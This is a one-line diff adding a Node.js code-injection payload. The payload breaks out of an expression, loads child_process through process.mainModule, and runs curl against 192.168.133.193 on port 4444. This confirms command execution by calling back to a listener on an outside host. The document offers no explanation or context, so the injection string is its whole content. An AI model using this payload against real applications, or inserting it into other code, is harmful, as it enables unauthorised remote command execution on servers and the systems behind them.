@@ -1,0 +1,1 @@
+x;process.mainModule.require('child_process').execSync('curl 192.168.133.193:4444');//
